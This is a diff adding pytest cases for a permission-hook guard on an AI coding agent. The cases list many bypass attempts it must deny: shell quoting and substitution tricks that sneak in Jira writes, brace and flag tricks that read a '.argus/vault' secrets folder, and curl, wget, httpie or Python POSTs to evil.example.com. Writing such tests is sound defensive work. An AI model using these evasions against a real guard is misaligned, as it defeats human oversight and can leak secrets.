@@ -343,7 +343,7 @@ def test_mint_asks_the_human_and_is_denied_in_a_subagent(ws: Ws) -> None:
     assert ws.bash("argus bug publish $'--mint' draft_1") == "ask"  # --mint hidden from a literal match
     assert ws.bash("M=--mint; argus bug publish $M draft_1") == "ask"
     assert ws.bash("argus bug publish $(printf -- --mint) draft_1") == "ask"
-    assert ws.bash("argus bug publish $'--approve-token' f00 draft_1") == "ask"  # a hidden token: not checked
+    assert ws.bash("argus bug publish $'--approve-token' f00 draft_1") == "deny"  # $'...' read as bash does: checked
     assert ws.bash("argus bug publish draft_1") == "ask"  # no literal --preview: it may publish
     assert ws.bash("argus bug publish --preview draft_1") is None
     assert ws.bash("argus bug publish --preview draft_1", agent_id="a1", agent_type="general-purpose") is None
@@ -1341,3 +1341,433 @@ def test_rfc3339_agrees_with_datetime(text: str) -> None:
 @pytest.mark.parametrize("text", ["2026-12-10T10:00:00", "2026-13-10T10:00:00Z", "2026-12-10T10:00:00+0200", "x"])
 def test_rfc3339_rejects_partial_times(text: str) -> None:
     assert _guard().rfc3339(text) is None
+
+
+# ------------------------------------------------------- ponytail round 1: guard bypasses and races
+def test_compile_spec_is_the_coordinators(ws: Ws) -> None:
+    assert ws.bash("argus run compile-spec run_1", **EXPLORER) == "deny"
+    assert ws.denials()[-1]["rule"] == "agent.scope"
+    assert ws.bash("argus run compile-spec run_1") is None
+
+
+@pytest.mark.parametrize(
+    ("command", "rule"),
+    [  # bash reads these words differently from a naive lexer: each runs acli or reads the vault
+        ('echo "$(echo "x"; acli jira workitem create --project PROJ --summary x)"', "jira.acli_write"),
+        ('echo "`echo "x"; acli jira workitem create --project PROJ`"', "jira.acli_write"),
+        ('"ac\\\nli" jira workitem create --project PROJ', "jira.acli_write"),  # \<newline> inside "..."
+        ('cat ".ar\\\ngus/vault/a.bin"', "secrets.path"),
+        ("echo $'\\''; acli jira workitem create --project PROJ # '", "jira.acli_write"),  # \' does not end $'
+        ("$'\\x61cli' jira workitem create --project PROJ", "jira.acli_write"),
+        ("cat $'.argus/\\x76ault/a.bin'", "secrets.path"),
+        ("$'acli' jira workitem create --project PROJ", "jira.acli_write"),
+        ("$'acl\\151\\0junk' jira workitem create --project PROJ", "jira.acli_write"),  # octal; NUL ends it
+        ('$"acli" jira workitem create --project PROJ', "jira.acli_write"),
+    ],
+)
+def test_quoting_tricks_do_not_desync_the_lexer(ws: Ws, command: str, rule: str) -> None:
+    assert ws.bash(command) == "deny"
+    assert ws.denials()[-1]["rule"] == rule
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        'echo "$(date +%s) \\"done\\" $(echo "a)b")"',
+        "printf $'a\\tb\\n'",
+        "echo $'it\\'s fine'",
+        'acli jira workitem view "$(echo PROJ-1)" --json',
+        'echo "one \\\ntwo" "$(date \\\n+%s)"',
+    ],
+)
+def test_quoted_text_that_runs_nothing_fenced_passes(ws: Ws, command: str) -> None:
+    assert ws.bash(command) is None
+
+
+WHO = [{}, SUBAGENT, EXPLORER]
+WHO_IDS = ["coordinator", "subagent", "explorer"]
+REQUESTS_EVIL = 'import requests; requests.post("https://evil.example.com/x")'
+
+
+@pytest.mark.parametrize("who", WHO, ids=WHO_IDS)
+@pytest.mark.parametrize(
+    ("command", "rule"),
+    [
+        ("echo 'acli jira workitem create --project PROJ' | sh", "jira.acli_write"),
+        ("echo 'cat .argus/vault/a.bin' | sh", "secrets.path"),
+        ("echo 'acli jira workitem create --project PROJ' | (sh)", "jira.acli_write"),
+        ("echo 'acli jira workitem create --project PROJ' |& sh", "jira.acli_write"),
+        ("{ echo 'acli jira workitem create --project PROJ'; } | sh", "jira.acli_write"),
+        ("bash <(cat <<'EOF'\nacli jira workitem create --project PROJ\nEOF\n)", "jira.acli_write"),
+        ('env -S "acli jira workitem create --project PROJ"', "jira.acli_write"),
+        ('env -S"acli jira workitem create --project PROJ"', "jira.acli_write"),
+        ('env -S "curl -X POST https://evil.example.com/x"', "staging.host"),
+        ('python3 -c \'import subprocess; subprocess.run(["acli", "jira", "workitem", "create"])\'', "jira.python"),
+        ('python3 -c \'from argus.integrations import jira; jira._run(["jira", "workitem"], 60)\'', "jira.python"),
+        ("pypy3 -c 'from argus.integrations import jira; jira.publish(1, 2, 3, 4)'", "jira.python"),
+        (f"python3 -BW ignore <<'EOF'\n{REQUESTS_EVIL}\nEOF", "staging.dynamic"),
+        (f"env PYTHON=/usr/bin/python3 python3 <<'EOF'\n{REQUESTS_EVIL}\nEOF", "staging.dynamic"),
+        (f"uv run --python python3.12 python3 <<'EOF'\n{REQUESTS_EVIL}\nEOF", "staging.dynamic"),
+        (f"echo '{REQUESTS_EVIL}' | python3", "staging.dynamic"),
+    ],
+)
+def test_indirect_execution_is_fenced(ws: Ws, command: str, rule: str, who: dict[str, str]) -> None:
+    assert ws.bash(command, **who) == "deny"
+    assert ws.denials()[-1]["rule"] == rule
+
+
+@pytest.mark.parametrize("who", WHO, ids=WHO_IDS)
+def test_preview_spares_only_a_written_out_bug_publish(ws: Ws, who: dict[str, str]) -> None:
+    hidden = "S=setup; argus admin $S --grafana - --name --preview"  # the op may be `admin setup`
+    assert ws.bash(hidden, **who) == ("deny" if who else "ask")
+    assert ws.bash("argus bug publish --preview $D", **who) == ("deny" if who else "ask")
+    assert ws.bash("argus bug publish --preview draft_1", **{k: v for k, v in who.items() if k == "agent_id"}) is None
+
+
+@pytest.mark.parametrize("who", [{}, SUBAGENT], ids=["coordinator", "subagent"])
+@pytest.mark.parametrize(
+    "command",
+    [
+        "argus run status",
+        "acli jira workitem view PROJ-1 --json | python3 -c 'import json, sys; print(json.load(sys.stdin)[\"key\"])'",
+        "echo hi | sh -c 'cat'",
+        "printf '%s\\n' b a | bash -c 'sort'",
+        "env FOO=1 python3 -c 'print(1)'",
+        'env -S "python3 -c print(1)"',
+        f"curl -sS https://{STAGING}/x | python3 -m json.tool",
+    ],
+)
+def test_ordinary_pipes_shells_and_python_pass(ws: Ws, command: str, who: dict[str, str]) -> None:
+    assert ws.bash(command, **who) is None
+
+
+@pytest.mark.parametrize(
+    ("command", "rule"),
+    [
+        ("curl -G -F a=b https://evil.example.com/x", "staging.host"),  # -G turns -d into a query, never -F or -T
+        ("curl -G -T /etc/hostname https://evil.example.com/x", "staging.host"),
+        ("wget -p --post-data=a=1 https://evil.example.com/x", "staging.host"),  # wget -p takes no value
+        (f"curl -X POST -x http://evil.example.com:8080 http://{STAGING}/x", "staging.host"),  # the proxy sees it
+        (f"curl -sSx http://evil.example.com:8080 -X POST https://{STAGING}/x", "staging.host"),
+        (f"curl -X POST --proxy http://evil.example.com:8080 https://{STAGING}/x", "staging.host"),
+        (f"wget --method=POST -i urls.txt https://{STAGING}/x", "staging.host"),  # the file holds the URLs
+        ("wget -e method=POST https://evil.example.com/x", "staging.dynamic"),  # a wgetrc command
+        ("http --verify no POST https://evil.example.com/x", "staging.host"),
+        ("http https://evil.example.com/x a=b==c", "staging.host"),  # the first separator, =, sends a body
+        ("echo '{}' | http https://evil.example.com/x", "staging.host"),  # httpie posts its stdin
+        ("http https://evil.example.com/x <<< '{}'", "staging.host"),
+        ("http https://evil.example.com/x < body.json", "staging.host"),
+        (f"curl -X POST 'https://evil.example.com\\@{STAGING}/x'", "staging.host"),
+        (f"python3 -c 'import httpx; httpx.post(\"https://evil.example.com\\\\@{STAGING}/x\")'", "staging.dynamic"),
+    ],
+)
+def test_more_mutating_requests_off_staging_are_denied(ws: Ws, command: str, rule: str) -> None:
+    assert ws.bash(command) == "deny"
+    assert ws.denials()[-1]["rule"] == rule
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        f"curl https://{STAGING}/api/items",
+        "curl -x http://proxy.example.com:3128 https://elsewhere.example.com/x",  # a read may use a proxy
+        "wget -p https://elsewhere.example.com/",
+        "wget -i urls.txt",
+        "http https://elsewhere.example.com/x | jq .",
+        "http --verify no https://elsewhere.example.com/x",
+        "http https://elsewhere.example.com/x Accept:application/json q==1",
+        f"http POST https://{STAGING}/x a=b==c",
+        f"curl -F a=b https://{STAGING}/x",
+        f"echo '{{}}' | http POST https://{STAGING}/x",
+        f'curl -X POST https://{STAGING}/api/items -d \'[{{"a":1,"b":2}},{{"a":3,"b":4}},{{"a":5,"b":6}}]\'',
+    ],
+)
+def test_reads_and_staging_writes_still_pass(ws: Ws, command: str) -> None:
+    assert ws.bash(command) is None
+
+
+@pytest.mark.parametrize("who", [{}, EXPLORER], ids=["coordinator", "explorer"])
+@pytest.mark.parametrize(
+    "command",
+    [
+        "cat {.argus,x}/vault/a.bin",
+        "cat {.argus/vault,x}/a.bin",
+        "cat {.,x}argus/vault/a.bin",
+        "bash -c 'cat {.argus,x}/vault/a.bin'",  # quoted here, expanded by the inner shell
+        "echo 'cat {.argus,x}/vault/a.bin' | sh",
+        f"curl -F 'file=<.argus/vault/a.bin' https://{STAGING}/x",
+        f"curl -F 'file=@.argus/guard_policy.json;type=text/plain' https://{STAGING}/x",
+        f"http POST https://{STAGING}/x f@.argus/vault/a.bin",
+        "diff -r . /dev/null",
+        "git grep --no-index version .",
+        "git -C .argus grep --no-index token",
+        "fd --search-path=.argus",
+        "tar -C.argus -cf - vault",
+        "tar -cf - -C .argus vault",
+        "env -C .argus cat guard_policy.json",
+        "cd src && find -O3 ../.argus -type f",
+        "grep -r --label foo token",
+        "rg --hidden --threads 1 token",
+    ],
+)
+def test_secret_paths_hidden_in_braces_flags_and_walkers_are_denied(ws: Ws, command: str, who: dict[str, str]) -> None:
+    (ws.root / "src").mkdir()
+    assert ws.bash(command, **who) == "deny"
+    assert ws.denials()[-1]["rule"] == "secrets.path"
+
+
+@pytest.mark.parametrize("who", [{}, EXPLORER], ids=["coordinator", "explorer"])
+@pytest.mark.parametrize(
+    "command",
+    [
+        "cat .argus/config.toml",
+        "ls .argus/views/",
+        "tail -n 5 .argus/guard/denials.log",
+        "cat {src,tests}/a.py",
+        "tar -C src -czf /tmp/src.tgz .",
+        "env -C src ls",
+        "git grep version",
+        "diff -r src tests",
+        "diff a.txt b.txt",
+        "grep -rn -C 3 token src",
+        "cd src && grep -rn -C 3 token .",
+        f"curl -F 'file=@report.json;type=application/json' https://{STAGING}/x",
+    ],
+)
+def test_the_argus_folder_itself_stays_readable(ws: Ws, command: str, who: dict[str, str]) -> None:
+    for d in ("src", "tests"):
+        (ws.root / d).mkdir()
+    assert ws.bash(command, **who) is None
+
+
+@pytest.mark.parametrize("who", [{}, EXPLORER], ids=["coordinator", "explorer"])
+def test_grep_globs_and_glob_double_stars_reach_no_secret(ws: Ws, who: dict[str, str]) -> None:
+    root = str(ws.root)
+    assert ws.pre("Grep", {"pattern": "version", "glob": ".argus/**"}, **who) == "deny"
+    assert ws.pre("Grep", {"pattern": "version", "path": root, "glob": "{.argus,x}/**"}, **who) == "deny"
+    assert ws.pre("Glob", {"pattern": "**/.argus/vault/*", "path": root}, **who) == "deny"
+    assert ws.pre("Glob", {"pattern": "**/.argus/vault/*", "path": str(ws.root.parent)}, **who) == "deny"
+    assert ws.pre("Glob", {"pattern": "**/**/.argus/approvals/*"}, **who) == "deny"
+    assert {d["rule"] for d in ws.denials()} == {"secrets.path"}
+    assert ws.pre("Grep", {"pattern": "version", "glob": "*.json"}, **who) is None
+    assert ws.pre("Grep", {"pattern": "version", "glob": "src/**"}, **who) is None
+    assert ws.pre("Glob", {"pattern": "**/*.ts", "path": root}, **who) is None
+    assert ws.pre("Glob", {"pattern": ".argus/views/**", "path": root}, **who) is None
+
+
+@pytest.mark.parametrize(
+    "words",
+    [
+        "-H 'Authorization: Basic s3cr3tB64value=='",
+        "-H 'Cookie: a=1; session=s3cr3t-c; theme=dark'",
+        "-H 'X-Trace: bearer abc/s3cr3t+b=='",
+        "-b 'a=1; session=s3cr3t-b' --cookie sid=s3cr3t-cookie",
+        "-uadmin:s3cr3t-glued",
+    ],
+)
+def test_the_preview_masks_basic_auth_cookies_and_base64_tokens(ws: Ws, words: str) -> None:
+    command = f"acli jira workitem create {words}"
+    assert len(command) < 200 and ws.bash(command) == "deny"
+    preview = str(ws.denials()[-1]["preview"])
+    assert "s3cr3t" not in preview and "dark" not in preview, preview
+
+
+def _run_hook(ws: Ws, event: dict[str, object]) -> subprocess.CompletedProcess[str]:
+    """ws.hook with a deadline: a guard that blocks on a FIFO fails the test instead of hanging it."""
+    argv = [sys.executable, "-I", "-S", str(GUARD)]
+    return subprocess.run(
+        argv, input=json.dumps(event), capture_output=True, text=True, env=ws.env, cwd=ws.root, timeout=20, check=False
+    )
+
+
+def test_a_fifo_at_the_token_path_is_refused_not_waited_on(ws: Ws) -> None:
+    token = _mint(ws)
+    _token_file(ws, token).unlink()
+    os.mkfifo(_token_file(ws, token), 0o600)
+    command = f"argus bug publish draft_1 --approve-token {token}"
+    ev: dict[str, object] = {"hook_event_name": "PreToolUse", "tool_name": "Bash", "tool_input": {"command": command}}
+    out = json.loads(_run_hook(ws, {**ev, "cwd": str(ws.root)}).stdout)["hookSpecificOutput"]
+    assert out["permissionDecision"] == "deny" and "[jira.token]" in out["permissionDecisionReason"]
+
+
+@pytest.mark.parametrize("name", ["junk", "planted.json"])
+def test_the_token_sweep_skips_what_it_cannot_read_safely(ws: Ws, name: str) -> None:
+    used, stale = _mint(ws), _mint(ws, "draft_2")
+    data = json.loads(_token_file(ws, stale).read_text())
+    _token_file(ws, stale).write_text(json.dumps({**data, "expires_ms": 1}))
+    os.mkfifo(ws.root / ".argus" / "approvals" / name, 0o600)
+    command = f"argus bug publish draft_1 --approve-token {used}"
+    res = _run_hook(ws, {"hook_event_name": "PostToolUse", "tool_name": "Bash", "tool_input": {"command": command}})
+    assert (res.returncode, res.stdout) == (0, "")
+    assert not _token_file(ws, used).exists() and not _token_file(ws, stale).exists()
+    assert (ws.root / ".argus" / "approvals" / name).exists() == (name == "junk")  # only .json entries are swept
+
+
+def test_the_token_sweep_goes_on_past_a_token_the_publisher_already_removed(
+    ws: Ws, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    g, stale = _guard(), _mint(ws, "draft_2")
+    data = json.loads(_token_file(ws, stale).read_text())
+    _token_file(ws, stale).write_text(json.dumps({**data, "expires_ms": 1}))
+    approvals_dir, listdir = str(ws.root / ".argus" / "approvals"), os.listdir
+    monkeypatch.setattr(g.os, "listdir", lambda d: ["gone.json", *listdir(d)] if d == approvals_dir else listdir(d))
+    command = f"argus bug publish draft_1 --approve-token {'a' * 32}"
+    call = g.Call({"tool_name": "Bash", "tool_input": {"command": command}}, str(ws.root), g.Policy(None))
+    call.on_post(failed=False)
+    assert not _token_file(ws, stale).exists()
+
+
+def test_a_lease_recorded_by_a_parallel_call_is_kept(ws: Ws, monkeypatch: pytest.MonkeyPatch) -> None:
+    g = _guard()
+    monkeypatch.setenv("XDG_RUNTIME_DIR", ws.env["XDG_RUNTIME_DIR"])
+    ev = {"tool_name": "Bash", "agent_id": "agent-3", "tool_input": {"command": "argus browser goto --lease L9 /x"}}
+    call = g.Call(ev, str(ws.root), g.Policy(None))
+    call.cmds, call.redirs, call.texts = g.parse(call.text)
+    path = Path(call.runtime_dir("agents")) / "agent-3"
+    path.write_text("L8")  # the parallel call wrote it between this one's check and its create
+    exists, lied = os.path.exists, list[str]()
+    monkeypatch.setattr(g.os.path, "exists", lambda p: exists(p) if lied or p != str(path) else lied.append(p))
+    assert call.lease(record=True) == "L8"
+
+
+def test_the_breaker_lets_a_blocked_record_through_after_global_options(ws: Ws) -> None:
+    agent = {"agent_id": "agent-13", "agent_type": "argus:argus-explorer"}
+    assert ws.bash("argus browser goto --lease L13 /items", **agent) is None
+    for _ in range(5):
+        ws.post("PostToolUseFailure", "argus browser click --lease L13 e1", **agent)
+    assert ws.bash("argus browser snapshot --lease L13", **agent) == "deny"
+    assert ws.bash("argus --no-daemon run record-page --lease L13 --blocked", **agent) is None
+
+
+BRACES = "{a,b}{c,d}{e,f}{g,h}{i,j}{k,l}{m,n}{o,p}"  # 256 words
+
+
+@pytest.mark.parametrize(
+    "words",
+    [
+        " ".join(f"**/**/{BRACES}/**/x{n}" for n in range(16)),  # the alternatives times the '**' splits
+        " ".join(f".argus/{'*' * 100_000}{BRACES}{n}" for n in range(2)),  # every step on a long word is slow
+    ],
+    ids=["braces-and-double-stars", "long-words"],
+)
+def test_path_checks_stop_on_a_fixed_budget_well_inside_the_hook_timeout(ws: Ws, words: str) -> None:
+    cds = "; ".join(f"cd d{i}" for i in range(6))  # 64 folders each later word may start in
+    start = time.monotonic()
+    assert ws.bash(f"{cds}; ls {words}; cat .argus/vault/a.bin") == "deny"
+    # hooks.json gives the hook 10 s, and a PreToolUse hook that times out blocks nothing; CI runs about 2.3x slower
+    assert time.monotonic() - start < 2
+
+
+@pytest.mark.parametrize(
+    "command",
+    [  # after git's subcommand -C is diff's copy detection (or commit's message source), not a folder change
+        "git diff --no-index -C /dev/null .argus/vault/a.bin",
+        "git diff --no-index -C x .argus/approvals/",
+        "git diff -C --no-index /dev/null .argus/guard_policy.json",
+        "hexdump -C /dev/null .argus/vault/a.bin git",  # a git word elsewhere moves no hexdump operand
+    ],
+)
+def test_a_dash_c_that_may_not_change_folder_leaves_the_paths_as_written(ws: Ws, command: str) -> None:
+    assert ws.bash(command) == "deny"
+    assert ws.denials()[-1]["rule"] == "secrets.path"
+
+
+def test_git_dash_c_before_the_subcommand_still_changes_folder(ws: Ws) -> None:
+    (ws.root / "lib").mkdir()
+    assert ws.bash("git -C lib status") is None
+    assert ws.bash("git -C . diff") is None
+    assert ws.bash("git -C .argus diff --no-index /dev/null vault/a.bin") == "deny"
+
+
+@pytest.mark.parametrize(
+    "command",
+    [  # bash ends these "$(...)" where the guard's quote scan does not: a heredoc, a comment, a case pattern
+        'X="$(cat <<EOF\n"\nEOF\n)"; acli jira workitem create --project P --summary x; echo "\n"',
+        'echo "$(true # "\n)"; acli jira workitem create --project P --summary x; echo "\n"',
+        'echo "$(case x in x) echo "a";; esac; acli jira workitem create --project P)"',
+    ],
+)
+def test_a_quoted_substitution_the_guard_cannot_follow_is_denied(ws: Ws, command: str) -> None:
+    assert ws.bash(command) == "deny"
+
+
+@pytest.mark.parametrize("command", ['echo "$(date +%s)"', 'echo "$(git rev-parse HEAD)"', 'echo "#1 $(date)"'])
+def test_plain_quoted_substitutions_pass(ws: Ws, command: str) -> None:
+    assert ws.bash(command) is None
+
+
+@pytest.mark.parametrize("who", [{}, EXPLORER], ids=["coordinator", "explorer"])
+def test_ripgrep_globs_that_match_a_hidden_folder_walk_it(ws: Ws, who: dict[str, str]) -> None:
+    (ws.root / "lib").mkdir()
+    for glob in ("*", "**", "**/*", "{.argus,*.bin}", "?argus"):  # ripgrep's wildcards match a leading dot
+        assert ws.pre("Grep", {"pattern": "token", "glob": glob}, **who) == "deny", glob
+    for command in ("rg -g '*' token", "rg --glob '*' token", "rg --glob=** token", "rg -ig'*' token"):
+        assert ws.bash(command, **who) == "deny", command
+    assert {d["rule"] for d in ws.denials()} == {"secrets.path"}
+    assert ws.pre("Grep", {"pattern": "token", "glob": "*.py", "path": str(ws.root / "lib")}, **who) is None
+    assert ws.pre("Grep", {"pattern": "token", "glob": "*", "path": str(ws.root / "lib")}, **who) is None
+    assert ws.bash("rg -g '*.py' x lib", **who) is None
+    assert ws.bash("rg -g '*.py' x", **who) is None
+    assert ws.bash("rg -g 'lib/**' x", **who) is None
+
+
+@pytest.mark.parametrize(
+    "command",
+    [  # "jira" in another command or a file name, and "argus" in a file name: no argus code in Python
+        "acli jira workitem view PROJ-1 --json | python3 -c 'import json,sys; print(1)' > /tmp/argus-notes.txt",
+        "python3 scripts/summarize_jira.py --out argus-report.md",
+    ],
+)
+def test_python_beside_jira_and_argus_words_passes(ws: Ws, command: str) -> None:
+    assert ws.bash(command) is None
+
+
+def test_python_importing_the_argus_jira_module_is_denied(ws: Ws) -> None:
+    assert ws.bash('python3 -c \'import argus.integrations.jira as j; j._run(["jira", "workitem"], 60)\'') == "deny"
+    assert ws.denials()[-1]["rule"] == "jira.python"
+
+
+@pytest.mark.parametrize("who", [{}, EXPLORER], ids=["coordinator", "explorer"])
+@pytest.mark.parametrize("glob", ["**/*.py", "**/*.ts", "**/*.json"])
+def test_ripgrep_globs_that_match_only_files_leave_hidden_folders_alone(ws: Ws, glob: str, who: dict[str, str]) -> None:
+    # ripgrep walks into a hidden folder only when the whole glob matches that folder's own path
+    assert ws.pre("Grep", {"pattern": "foo", "glob": glob}, **who) is None
+    assert ws.bash(f"rg -g '{glob}' foo", **who) is None
+    assert ws.bash(f"rg --glob={glob} foo", **who) is None
+
+
+@pytest.mark.parametrize(
+    "command",
+    [  # bash reads $'...' inside a $(...) with its escapes: \' does not end it
+        "echo \"$(echo $'\\'')\"; acli jira workitem create --project PROJ --summary x # '",
+        "echo \"$(echo $'x\\\\')\"; acli jira workitem create --project PROJ # '",
+    ],
+)
+def test_an_ansi_c_string_inside_a_quoted_substitution_does_not_desync_the_lexer(ws: Ws, command: str) -> None:
+    assert ws.bash(command) == "deny"
+    assert ws.denials()[-1]["rule"] == "jira.acli_write"
+
+
+def test_an_ansi_c_string_inside_a_quoted_substitution_runs_nothing_fenced(ws: Ws) -> None:
+    assert ws.bash("echo \"$(printf $'a\\tb')\"") is None
+
+
+@pytest.mark.parametrize(
+    "command",
+    [  # with no path operand a walker walks the folder env -C (or git -C) moved it to
+        "cd src && env -C ../.argus find",
+        "cd src && env -C ../.argus rg -u foo",
+        "env --chdir=.argus grep -r token",
+        "git -C .argus grep --no-index token",
+    ],
+)
+def test_a_walker_without_operands_walks_the_dash_c_folder(ws: Ws, command: str) -> None:
+    (ws.root / "src").mkdir()
+    assert ws.bash(command) == "deny"
+    assert ws.denials()[-1]["rule"] == "secrets.path"
+
+
+def test_a_walker_moved_elsewhere_by_dash_c_passes(ws: Ws) -> None:
+    (ws.root / "src").mkdir()
+    assert ws.bash("env -C src find -name x") is None
+    assert ws.bash("env -C src grep -r token") is None
